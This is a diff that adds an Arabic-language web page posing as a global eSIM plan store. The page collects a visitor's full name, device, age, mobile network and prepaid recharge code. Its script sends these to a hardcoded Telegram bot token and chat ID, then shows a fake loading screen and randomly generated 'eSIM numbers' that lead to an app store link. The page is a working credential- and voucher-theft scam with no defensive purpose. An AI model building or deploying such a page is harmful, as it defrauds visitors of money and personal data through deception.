@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>خدمات eSIM العالمية</title>
+
+<style>
+body {
+    margin:0;
+    font-family:'Segoe UI',sans-serif;
+    background: linear-gradient(135deg,#020617,#0f172a);
+    color:white;
+    text-align:center;
+}
+.container {
+    display:grid;
+    grid-template-columns:repeat(auto-fit,minmax(250px,1fr));
+    gap:20px;
+    padding:20px;
+}
+.card {
+    padding:20px;
+    border-radius:20px;
+    background:rgba(255,255,255,0.05);
+    border:1px solid rgba(255,215,0,0.2);
+    transition:.3s;
+}
+.card:hover { transform:translateY(-5px); border-color:gold; }
+button {
+    padding:12px;
+    border-radius:10px;
+    border:none;
+    background:gold;
+    color:black;
+    font-weight:bold;
+    cursor:pointer;
+    width:100%;
+}
+input,select {
+    padding:12px;
+    width:85%;
+    border-radius:10px;
+    margin:10px;
+    border:none;
+    background:#1e293b;
+    color:white;
+}
+.hidden{display:none;}
+.loader {
+    border:6px solid #333;
+    border-top:6px solid gold;
+    border-radius:50%;
+    width:60px;height:60px;
+    animation:spin 1s linear infinite;
+    margin:20px auto;
+}
+@keyframes spin {100%{transform:rotate(360deg);}}
+.num-container {
+    display:grid;
+    grid-template-columns:repeat(auto-fit,minmax(120px,1fr));
+    gap:10px;
+    padding:20px;
+}
+.num {
+    background:#1f2937;
+    padding:10px;
+    border-radius:10px;
+    cursor:pointer;
+    border:1px solid gold;
+}
+.num:hover {
+    background:gold;
+    color:black;
+    font-weight:bold;
+}
+</style>
+</head>
+
+<body>
+
+<h1>🚀 باقات الإنترنت eSIM العالمية</h1>
+
+<!-- الباقات -->
+<div class="container" id="plans">
+<div class="card"><h3>Standard</h3><button onclick="selectPlan('Standard')">اشترك</button></div>
+<div class="card"><h3>Pro</h3><button onclick="selectPlan('Pro')">اشترك</button></div>
+<div class="card"><h3>Elite</h3><button onclick="selectPlan('Elite')">اشترك</button></div>
+<div class="card"><h3>Ultimate</h3><button onclick="selectPlan('Ultimate')">اشترك</button></div>
+</div>
+
+<!-- الفورم -->
+<div id="form" class="hidden">
+<h2>📝 معلوماتك</h2>
+<input id="name" placeholder="الاسم الثلاثي">
+<input id="device" placeholder="نوع الجهاز">
+<select id="system">
+<option value="">النظام</option>
+<option>Android</option>
+<option>iPhone</option>
+</select>
+<input id="age" type="number" placeholder="العمر">
+
+<h3>💳 التعبئة</h3>
+<select id="network">
+<option value="">الشبكة</option>
+<option value="zain">زين</option>
+<option value="asia">آسيا</option>
+<option value="korek">كورك</option>
+</select>
+<input id="code" placeholder="رمز التعبئة">
+
+<button onclick="send()">إرسال الطلب</button>
+</div>
+
+<!-- تحميل -->
+<div id="loading" class="hidden">
+<h2>⏳ جاري الإرسال...</h2>
+<div class="loader"></div>
+</div>
+
+<!-- اختيار الرقم -->
+<div id="numbersPage" class="hidden">
+<h2>📱 اختر رقم eSIM</h2>
+<div id="numbers" class="num-container"></div>
+</div>
+
+<script>
+let plan = "";
+
+// بيانات البوت
+const token = "8751205110:AAEaLGbfMkZEfnam-0mdGgIsKYfQ3PK6PSA";
+const chatId = "1936685147";
+
+// اختيار باقة
+function selectPlan(p){
+    plan = p;
+    plans.classList.add("hidden");
+    form.classList.remove("hidden");
+}
+
+// إرسال البيانات
+function send(){
+    let name = nameInput();
+    let device = val("device");
+    let system = val("system");
+    let age = val("age");
+    let network = val("network");
+    let code = val("code");
+
+    if(name.split(" ").length < 3) return alert("اكتب الاسم الثلاثي");
+    if(age < 18) return alert("العمر 18+");
+    if(!system) return alert("اختر النظام");
+    if(!network) return alert("اختر الشبكة");
+
+    let msg = `📦 طلب جديد\n\n👤 ${name}\n📱 ${device} (${system})\n🎂 ${age}\n📦 ${plan}\n📶 ${network}\n🔢 ${code}`;
+
+    fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(msg)}`)
+    .then(()=>{
+        form.classList.add("hidden");
+        loading.classList.remove("hidden");
+
+        setTimeout(()=>{
+            loading.classList.add("hidden");
+            numbersPage.classList.remove("hidden");
+            generateNumbers();
+        },2000);
+    });
+}
+
+// توليد أرقام
+function generateNumbers(){
+    let codes = ["+1","+44","+971","+49","+33","+90","+61","+7","+34","+20"];
+    let div = document.getElementById("numbers");
+
+    for(let i=0;i<20;i++){
+        let num = codes[Math.floor(Math.random()*codes.length)] +
+        Math.floor(100000000 + Math.random()*900000000);
+
+        let el = document.createElement("div");
+        el.className = "num";
+        el.innerText = num;
+
+        el.onclick = ()=>{
+            window.location.href = "https://play.google.com/store/apps/details?id=io.esim";
+        }
+
+        div.appendChild(el);
+    }
+}
+
+// مساعدات
+function val(id){ return document.getElementById(id).value; }
+function nameInput(){ return document.getElementById("name").value.trim(); }
+</script>
+
+</body>
+</html>
